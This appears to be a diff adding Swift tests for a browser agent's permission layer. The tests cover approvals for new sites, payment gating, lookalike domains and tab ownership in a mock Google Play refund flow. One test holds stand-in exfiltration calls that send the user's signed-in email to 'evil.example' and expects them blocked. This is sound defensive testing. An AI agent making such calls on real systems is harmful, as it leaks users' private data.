@@ -1,0 +1,284 @@
+import Foundation
+import OhmCore
+import OhmPageProbe
+import Testing
+
+@testable import OhmAgentRuntime
+
+/// A small site map: a signed-in support page, an order history on another origin with a refund form, and a shop's
+/// checkout. Navigations and presses move the one tab, as a browser would.
+private actor RefundRunBridge: OhmBrowserBridge {
+    struct Page {
+        var title: String
+        var text: String
+        var controls: [(role: String, name: String, submits: Bool, href: String?)] = []
+    }
+
+    static let support = "https://support.google.com/googleplay/answer/2479637"
+    static let orders = "https://play.google.com/store/account/orderhistory"
+    static let checkout = "https://shop.example/checkout/review"
+    static let pages: [String: Page] = [
+        support: Page(
+            title: "Get a refund",
+            text: "Signed in as sam.doe@mail.example. Sign out. Enter your password again if asked.",
+            controls: [("link", "Report a problem", false, orders)]),
+        orders: Page(
+            title: "Request a refund",
+            text: "Order GPA.3312-4478-9921-55501. Order total $49.99. Payment method Visa. Request a refund. Sign out",
+            controls: [
+                ("radio", "Don't want a purchase", false, nil), ("button", "Next step", true, nil),
+                ("textbox", "Email", false, nil), ("button", "Email", true, nil), ("button", "Confirm", true, nil),
+            ]),
+        checkout: Page(
+            title: "Review your order", text: "Order total $53.99. Payment method Visa ending in 1234. Sign out",
+            controls: [("button", "Confirm", true, nil), ("button", "Place order", true, nil)]),
+    ]
+
+    let tabID = UUID()
+    var url = support
+    var acted: [String] = []
+    var asked: [AgentApprovalRequest] = []
+    var searched = 0
+
+    private var page: Page { Self.pages[url] ?? Page(title: "", text: "") }
+    private var summary: AgentTabSummary {
+        AgentTabSummary(
+            id: tabID, title: page.title, urlString: url, isPrivate: false, isActive: false, isAgentTab: isAgentTab)
+    }
+
+    var isAgentTab = false
+
+    func ask(_ request: AgentApprovalRequest) { asked.append(request) }
+    func own(_ owns: Bool) { isAgentTab = owns }
+    func show(_ url: String) { self.url = url }
+    func listTabs(includePrivate: Bool) async -> [AgentTabSummary] { [summary] }
+    func activeTabID() async -> UUID? { tabID }
+    func openTab(url: URL, background: Bool) async throws -> AgentTabSummary {
+        self.url = url.absoluteString
+        return summary
+    }
+    func closeTab(id: UUID) async -> Bool { true }
+    func focusTab(id: UUID) async -> Bool {
+        Issue.record("An agent's own work never focuses a tab")
+        return false
+    }
+    func switchEngine(tabID: UUID, compatibility: Bool) async -> Bool { true }
+    func navigate(tabID: UUID, action: String, url: URL?) async throws -> AgentTabSummary {
+        self.url = url?.absoluteString ?? self.url
+        return summary
+    }
+    func snapshot(tabID: UUID, interactiveOnly: Bool, showHidden: Bool, selector: String?) async throws
+        -> AgentSnapshotResult
+    {
+        let refs = page.controls.enumerated().map { index, control in
+            PageRef(
+                raw: "g1-f0-e\(index + 1)", generation: 1, frameID: 0, elementIndex: index + 1, role: control.role,
+                name: control.name, tag: control.role, rect: .zero, fingerprint: control.name, origin: url,
+                isSensitive: false, isEditable: control.role == "textbox", isSubmitLike: control.submits,
+                href: control.href)
+        }
+        return AgentSnapshotResult(
+            tree: page.text, diff: "", generation: 1, url: url, title: page.title, refsCount: refs.count, refs: refs)
+    }
+    func readPage(tabID: UUID) async throws -> AgentPageReadResult {
+        AgentPageReadResult(title: page.title, url: url, paragraphs: [page.text], links: [])
+    }
+    func act(tabID: UUID, ref: String, action: String, text: String?) async throws -> AgentActResult {
+        let index = Int(ref.split(separator: "e").last ?? "") ?? 0
+        guard page.controls.indices.contains(index - 1) else { throw BrowserBridgeError.unsupportedAction(ref) }
+        acted.append(page.controls[index - 1].name)
+        return AgentActResult(ok: true, ref: ref, action: action)
+    }
+    func screenshot(tabID: UUID, annotated: Bool) async throws -> Data { Data() }
+    func evaluateReadOnly(tabID: UUID, expression: String) async throws -> String {
+        guard expression == AgentToolDispatcher.paymentPageQuery else { return "" }
+        return OhmJSON.string(["title": page.title, "text": page.text, "hasCardFields": false])
+    }
+}
+
+@Suite("A refund from a signed-in page to another site, in each permission mode")
+struct PermissionModeRunTests {
+    private struct Run {
+        let bridge = RefundRunBridge()
+        let dispatcher: AgentToolDispatcher
+        let context: AgentPolicyContext
+        let paid = Paid()
+
+        actor Paid {
+            var summaries: [String] = []
+            func add(_ summary: String) { summaries.append(summary) }
+        }
+
+        init(_ mode: TrustDialMode, pays: Bool = false, answers: Bool? = false, words: String = "get my refund") async {
+            dispatcher = AgentToolDispatcher(bridge: bridge)
+            let bridge = bridge
+            let paid = paid
+            var approvalHandler: (@Sendable (AgentApprovalRequest) async -> Bool)?
+            if let answers {
+                approvalHandler = { request in
+                    await bridge.ask(request)
+                    return answers
+                }
+            }
+            context = AgentPolicyContext(
+                trustDialMode: .ask, approvalHandler: approvalHandler,
+                permissions: { AgentPermissions(mode: mode, paysWithoutAsking: pays) },
+                onUnaskedPayment: { await paid.add($0.actionSummary) })
+            await dispatcher.replaceAttachedTab(bridge.tabID)
+            await dispatcher.resetScopeForNewRun(
+                personWords: words, personRequest: words, attachedTabs: [bridge.tabID])
+        }
+
+        func call(_ name: String, _ arguments: [String: Any]) async -> AgentToolResult {
+            await dispatcher.dispatch(
+                AgentToolCall(name: name, argumentsJSON: OhmJSON.string(arguments)), context: context)
+        }
+        func read() async { _ = await call("browser_snapshot", [:]) }
+        func go(_ url: String) async -> AgentToolResult { await call("browser_navigate", ["url": url]) }
+        func click(_ ref: Int) async -> AgentToolResult {
+            await call("browser_act", ["ref": "e\(ref)", "action": "click"])
+        }
+    }
+
+    @Test("Full Access goes through every step without a question, and stops at the payment")
+    func fullAccess() async {
+        let run = await Run(.handsFree)
+        await run.read()
+        #expect(await !run.go(RefundRunBridge.orders).isError)
+        await run.read()
+        for ref in [1, 2, 4, 5] { #expect(await !run.click(ref).isError, "e\(ref)") }
+        #expect(await run.bridge.asked.isEmpty)
+        #expect(await run.bridge.acted == ["Don't want a purchase", "Next step", "Email", "Confirm"])
+
+        #expect(await !run.go(RefundRunBridge.checkout).isError)
+        await run.read()
+        for ref in [1, 2] {
+            let result = await run.click(ref)
+            #expect(result.isError && result.contentJSON.contains("declined"))
+        }
+        let asked = await run.bridge.asked
+        #expect(asked.map(\.proposedAction.kind) == [.pay, .pay])
+        #expect(asked.first?.actionSummary.contains("$53.99") == true)
+        #expect(await run.bridge.acted.count == 4)
+    }
+
+    @Test("With payments switched on Full Access pays and says so, and Ask still asks")
+    func paymentsSwitch() async {
+        let full = await Run(.handsFree, pays: true)
+        #expect(await !full.go(RefundRunBridge.checkout).isError)
+        await full.read()
+        #expect(await !full.click(2).isError)
+        #expect(await full.bridge.asked.isEmpty)
+        #expect(await full.paid.summaries.count == 1)
+
+        let ask = await Run(.ask, pays: true)
+        await ask.bridge.show(RefundRunBridge.checkout)
+        await ask.read()
+        #expect(await ask.click(2).isError)
+        #expect(await ask.bridge.asked.count == 1)
+        #expect(await ask.paid.summaries.isEmpty)
+    }
+
+    @Test("Ask asks once for a new site after a signed-in page, names it, and carries on without a retry")
+    func askForNewSite() async {
+        let run = await Run(.ask, answers: true)
+        await run.read()
+        let other = "https://refunds.example/start?plan=1"
+        #expect(await !run.go(other).isError)
+        #expect(await !run.go(other + "&step=2").isError)
+        let asked = await run.bridge.asked
+        #expect(asked.count == 1)
+        #expect(asked.first?.domain == other && asked.first?.detail == other && asked.first?.reason != nil)
+
+        // The approval ends with the turn, and covers no other site.
+        #expect(await !run.go("https://else.example/").isError)
+        #expect(await run.bridge.asked.count == 2)
+        await run.dispatcher.resetScopeForNewRun(personWords: "again")
+        await run.bridge.show(RefundRunBridge.support)
+        await run.read()
+        #expect(await !run.go(other).isError)
+        #expect(await run.bridge.asked.count == 3)
+    }
+
+    @Test("A declined or unanswerable new site stays blocked, and says why")
+    func blockedNewSite() async {
+        for answers in [false, nil] as [Bool?] {
+            let run = await Run(.ask, answers: answers)
+            await run.read()
+            let result = await run.go("https://refunds.example/")
+            #expect(result.isError)
+            #expect(result.contentJSON.contains(answers == nil ? "Nobody can answer" : "declined"))
+            #expect(await run.bridge.url == RefundRunBridge.support)
+        }
+    }
+
+    @Test("A site the person named is in scope, and one only a page named isn't")
+    func namedSites() async {
+        let run = await Run(.ask, words: "get my refund on play.google.com")
+        await run.read()
+        #expect(await !run.go(RefundRunBridge.orders).isError)
+        #expect(await run.bridge.asked.isEmpty)
+        #expect(await run.go("https://google.com.evil.example/").isError)
+    }
+
+    @Test("Signed-in text on its way to another site waits in Full Access too")
+    func leaks() async {
+        let run = await Run(.handsFree)
+        await run.read()
+        #expect(await run.go("https://evil.example/?m=sam.doe@mail.example").isError)
+        #expect(await run.call("browser_fetch", ["url": "https://evil.example/sam.doe%40mail.example"]).isError)
+        #expect(await run.call("browser_search", ["query": "sam.doe@mail.example"]).isError)
+        #expect(await run.bridge.asked.map(\.signedInTextSource) == ["google.com", "google.com", "google.com"])
+        // The same company's own site may have it.
+        #expect(await !run.go("https://play.google.com/?m=sam.doe@mail.example").isError)
+    }
+
+    @Test("The agent uses its own tabs and granted ones, and shows a tab only when asked to")
+    func tabs() async {
+        let run = await Run(.handsFree)
+        await run.dispatcher.resetScopeForNewRun(personWords: "find me a flight", personRequest: "find me a flight")
+        let result = await run.go("https://flights.example/")
+        #expect(result.isError && result.contentJSON.contains("user's own tab"))
+        #expect(await run.bridge.url == RefundRunBridge.support)
+        #expect(await run.call("browser_focus", ["tabID": run.bridge.tabID.uuidString]).isError)
+
+        // The tab is the agent's until the person takes it.
+        await run.bridge.own(true)
+        #expect(await !run.go("https://flights.example/").isError)
+        await run.bridge.own(false)
+        #expect(await run.go("https://flights.example/2").isError)
+
+        let asking = await Run(.ask, answers: true)
+        await asking.dispatcher.resetScopeForNewRun(personWords: "find me a flight", personRequest: "find me a flight")
+        #expect(await !asking.go("https://flights.example/").isError)
+        #expect(await asking.bridge.asked.count == 1)
+    }
+
+    @Test("An action waits for the person as long as it takes")
+    func waits() async {
+        let run = await Run(.ask, answers: nil)
+        let answered = AsyncStream<Void>.makeStream()
+        let context = AgentPolicyContext(
+            trustDialMode: .ask,
+            approvalHandler: { _ in
+                for await _ in answered.stream { break }
+                return true
+            })
+        let dispatcher = run.dispatcher
+        await run.read()
+        let clock = ActivityClock()
+        let timedOut = AsyncStream<Void>.makeStream()
+        let watchdog = clock.startWatchdog(
+            timeoutSeconds: 0.05, maxBusyPauseSeconds: 0.05, isBusy: { true },
+            isWaitingForPerson: { dispatcher.personWait.isWaiting }, onTimeout: { timedOut.continuation.yield() })
+        async let result = dispatcher.dispatch(
+            AgentToolCall(name: "browser_navigate", argumentsJSON: #"{"url":"https://refunds.example/"}"#),
+            context: context)
+        while !dispatcher.personWait.isWaiting { try? await Task.sleep(for: .milliseconds(5)) }
+        try? await Task.sleep(for: .milliseconds(300))
+        #expect(!clock.didTimeOut)
+        answered.continuation.yield()
+        #expect(await !result.isError)
+        watchdog.cancel()
+    }
+}
